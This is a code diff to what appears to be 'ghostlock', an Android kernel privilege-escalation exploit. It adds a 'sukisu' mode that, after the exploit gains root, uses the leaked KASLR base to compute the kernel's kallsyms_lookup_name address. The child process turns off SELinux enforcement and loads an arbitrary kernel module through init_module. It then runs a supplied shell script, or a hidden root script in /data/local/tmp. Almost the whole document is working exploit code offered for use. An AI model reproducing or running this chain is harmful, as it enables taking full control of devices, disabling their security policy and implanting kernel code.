@@ -16,6 +16,9 @@
 #include <sys/utsname.h>
 
 const struct kernel_offsets *active_offsets = NULL;
+static int g_sukisu_mode;
+static const char *g_sukisu_ko_path;
+static const char *g_sukisu_setup_path;
 
 /* Override target.h _OFF macros with dynamic offsets from offsets.h table */
 #undef SELINUX_ENFORCING_OFF
@@ -1030,12 +1033,101 @@ struct child_shared {
   volatile int cmd;          /* parent: 1 = run getuid check */
   volatile int ack;          /* child: incremented after getuid returns */
   volatile unsigned int uid;
+  volatile uint64_t kln;     /* runtime kallsyms_lookup_name for SukiSU late-load */
 };
 
 struct child_pipes {
   int task_r, task_w, cmd_r, cmd_w, uid_r, uid_w;
   struct child_shared *sh;
 };
+
+static char *read_whole_file(const char *path, size_t *out_len) {
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return NULL;
+  struct stat st;
+  if (fstat(fd, &st) < 0 || st.st_size <= 0 || st.st_size > (32 << 20)) {
+    close(fd);
+    errno = EINVAL;
+    return NULL;
+  }
+  size_t len = (size_t)st.st_size;
+  char *buf = malloc(len);
+  if (!buf) {
+    close(fd);
+    errno = ENOMEM;
+    return NULL;
+  }
+  size_t got = 0;
+  while (got < len) {
+    ssize_t n = read(fd, buf + got, len - got);
+    if (n < 0) {
+      if (errno == EINTR) continue;
+      int e = errno;
+      free(buf);
+      close(fd);
+      errno = e;
+      return NULL;
+    }
+    if (n == 0) break;
+    got += (size_t)n;
+  }
+  close(fd);
+  if (got != len) {
+    free(buf);
+    errno = EIO;
+    return NULL;
+  }
+  *out_len = len;
+  return buf;
+}
+
+static int run_sukisu_flow(uint64_t kln) {
+  char ctx[128], enforce[32], sig[32];
+  read_first_line("/proc/self/attr/current", ctx, sizeof(ctx));
+  read_first_line("/sys/fs/selinux/enforce", enforce, sizeof(enforce));
+  read_first_line("/sys/module/module/parameters/sig_enforce", sig, sizeof(sig));
+  pr_info("[sukisu] pre-load uid=%d ctx=%s enforce=%s sig_enforce=%s kln=0x%llx\n",
+          getuid(), ctx, enforce, sig, (unsigned long long)kln);
+  if (!g_sukisu_ko_path || !g_sukisu_ko_path[0] ||
+      !g_sukisu_setup_path || !g_sukisu_setup_path[0]) {
+    pr_error("[sukisu] usage: ghostlock sukisu <module.ko> <setup.sh>\n");
+    return 1;
+  }
+  size_t ko_len = 0;
+  char *ko = read_whole_file(g_sukisu_ko_path, &ko_len);
+  if (!ko) {
+    pr_error("[sukisu] cannot read %s errno=%d\n", g_sukisu_ko_path, errno);
+    return 1;
+  }
+  char params[96];
+  snprintf(params, sizeof(params), "kln=0x%llx level=3", (unsigned long long)kln);
+  errno = 0;
+  long ir = syscall(__NR_init_module, ko, (unsigned long)ko_len, params);
+  int ie = errno;
+  free(ko);
+  pr_info("[sukisu] init_module(%zu bytes) ret=%ld errno=%d\n", ko_len, ir, ir ? ie : 0);
+  if (ir != 0) {
+    pr_error("[sukisu] module load failed: %s\n", strerror(ie));
+    return 1;
+  }
+  read_first_line("/proc/self/attr/current", ctx, sizeof(ctx));
+  read_first_line("/sys/fs/selinux/enforce", enforce, sizeof(enforce));
+  pr_success("[sukisu] module loaded ctx=%s enforce=%s\n", ctx, enforce);
+  pid_t sp = fork();
+  if (sp == 0) {
+    execl("/system/bin/sh", "sh", g_sukisu_setup_path, NULL);
+    _exit(127);
+  }
+  if (sp < 0) {
+    pr_error("[sukisu] fork setup failed errno=%d\n", errno);
+    return 1;
+  }
+  int st = 0;
+  waitpid(sp, &st, 0);
+  int rc = WIFEXITED(st) ? WEXITSTATUS(st) : 128;
+  pr_info("[sukisu] setup exit=%d\n", rc);
+  return rc == 0 ? 0 : 1;
+}
 
 static void child_main(struct child_pipes *p) {
   close(p->task_r); close(p->cmd_w); close(p->uid_r);
@@ -1135,6 +1227,10 @@ static void child_main(struct child_pipes *p) {
 
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
     if (efd >= 0) { write(efd, "0", 1); close(efd); }
+    if (g_sukisu_mode) {
+      int rc = run_sukisu_flow(sh->kln);
+      _exit(rc ? 1 : 0);
+    }
     execl("/system/bin/sh", "sh", "/data/local/tmp/.ghostlock_root.sh", NULL);
     _exit(1);
   }
@@ -1289,6 +1385,19 @@ int run_exploit(int argc, char **argv) {
   }
   pr_success("child parked in userspace (W2 cred swap is syscall-free)\n");
 
+  if (g_sukisu_mode) {
+    if (!active_offsets->off_kallsyms_lookup_name) {
+      pr_error("sukisu: missing off_kallsyms_lookup_name for %s\n", active_offsets->uname_r);
+      kill(child, SIGKILL);
+      waitpid(child, NULL, 0);
+      return 1;
+    }
+    sh->kln = kaslr_base + active_offsets->off_kallsyms_lookup_name;
+    pr_info("sukisu: kln=0x%llx (base=0x%llx + 0x%llx)\n",
+            (unsigned long long)sh->kln, (unsigned long long)kaslr_base,
+            (unsigned long long)active_offsets->off_kallsyms_lookup_name);
+  }
+
   int got_root = 0;
   unsigned long last_spin = sh->spin;
   int last_ack = sh->ack;
@@ -1427,5 +1536,14 @@ int main(int argc, char **argv) {
         return run_bootstrap();
     if (argc > 1 && strcmp(argv[1], "--write1") == 0)
         return run_write1_only();
+    if (argc > 1 && strcmp(argv[1], "sukisu") == 0) {
+        if (argc < 4) {
+            pr_error("usage: %s sukisu <module.ko> <setup.sh>\n", argv[0]);
+            return 1;
+        }
+        g_sukisu_mode = 1;
+        g_sukisu_ko_path = argv[2];
+        g_sukisu_setup_path = argv[3];
+    }
     return run_exploit(argc, argv);
 }
